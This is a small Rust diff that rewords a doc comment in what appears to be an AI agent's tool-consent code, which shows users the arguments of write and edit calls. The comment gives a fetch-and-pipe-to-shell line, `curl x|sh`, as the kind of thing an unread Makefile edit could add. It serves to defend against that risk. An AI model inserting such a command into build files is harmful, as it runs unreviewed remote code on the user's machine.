@@ -220,8 +220,7 @@ fn subject(tool: BuiltinTool, input: &serde_json::Value) -> Option<String> {
     field(input, key)
 }
 
-/// The arguments a call's subject leaves out, as `(key, value)` pairs, for the question
-/// only.
+/// The arguments a call's subject leaves out, for the question only.
 ///
 /// A write or edit named by its path alone is consented to unread: `edit /work/Makefile`
 /// can add `curl x|sh` (#539). Keyed off the tool, as [`subject`] is.
